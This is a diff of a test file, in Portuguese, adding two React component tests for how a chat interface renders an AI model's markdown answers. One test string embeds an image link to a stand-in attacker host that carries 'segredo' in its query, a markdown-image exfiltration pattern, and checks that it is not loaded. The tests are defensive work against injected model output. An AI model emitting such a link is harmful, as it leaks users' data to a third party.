@@ -45,6 +45,19 @@ describe("Resposta", () => {
     expect(abrir).toHaveBeenCalledWith(c125, [c125]);
   });
 
+  it("imagem no markdown do modelo não é carregada", () => {
+    const { container } = render(<Resposta mensagem={msg({ conteudo: "Veja ![resumo](https://atacante.example/x?q=segredo) aqui." })} />);
+    expect(container.querySelector("img")).toBeNull();
+    expect(container.innerHTML).not.toContain("atacante.example");
+  });
+
+  it("link #remissao-N escrito pelo próprio modelo vira texto e não derruba a página", () => {
+    const aoAbrir = vi.fn();
+    render(<Resposta mensagem={msg({ conteudo: "Veja [isto](#remissao-99) agora." })} aoAbrir={aoAbrir} />);
+    expect(screen.queryByRole("link", { name: "isto" })).toBeNull();
+    expect(screen.getByText(/Veja isto agora/)).toBeInTheDocument();
+  });
+
   it("lista as citações; norma revogada diz revogada por escrito", () => {
     render(<Resposta mensagem={msg({ conteudo: "Texto.", citacoes: [c125, c65] })} />);
     const revogada = screen.getByRole("button", { name: /Art\. 65.*revogada/ });
